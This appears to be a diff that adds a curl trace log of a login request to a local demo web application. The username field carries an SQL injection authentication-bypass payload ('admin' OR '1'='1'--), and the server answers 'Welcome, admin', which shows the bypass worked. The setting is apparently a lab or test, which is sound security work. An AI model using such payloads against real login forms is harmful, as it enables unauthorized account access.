@@ -1,0 +1,36 @@
+*   Trying 127.0.0.1:18080...
+* Established connection to 127.0.0.1 (127.0.0.1 port 18080) from 127.0.0.1 port 38402 
+* using HTTP/1.x
+=> Send header, 154 bytes (0x9a)
+0000: POST /login HTTP/1.1
+0016: Host: 127.0.0.1:18080
+002d: User-Agent: curl/8.23.0
+0046: Accept: */*
+0053: Content-Length: 58
+0067: Content-Type: application/x-www-form-urlencoded
+0098: 
+=> Send data, 58 bytes (0x3a)
+0000: username=admin%27+OR+%271%27%3D%271%27--&password=anything
+* upload completely sent off: 58 bytes
+* HTTP 1.0, assume close after body
+<= Recv header, 17 bytes (0x11)
+0000: HTTP/1.0 200 OK
+<= Recv header, 48 bytes (0x30)
+0000: Server: exocomp-demo-webapp/1.0 Python/3.12.13
+<= Recv header, 37 bytes (0x25)
+0000: Date: Mon, 14 Dec 2026 11:19:02 GMT
+<= Recv header, 41 bytes (0x29)
+0000: Content-Type: text/plain; charset=utf-8
+<= Recv header, 21 bytes (0x15)
+0000: Content-Length: 398
+<= Recv header, 2 bytes (0x2)
+0000: 
+<= Recv data, 398 bytes (0x18e)
+0000: <!doctype html>.<html lang="en">.<head>.  <meta charset="utf-8">
+0040: .  <title>Login</title>.  <style>.    body { font-family: sans-s
+0080: erif; max-width: 54rem; margin: 2rem auto; line-height: 1.5; }. 
+00c0:    input, textarea, button { display: block; margin: 0.35rem 0; 
+0100: }.    textarea, input { width: 100%; }.    li { margin: 0.35rem 
+0140: 0; }.  </style>.</head>.<body>.<p>Welcome, admin (admin).</p>.</
+0180: body>.</html>.
+* shutting down connection #0
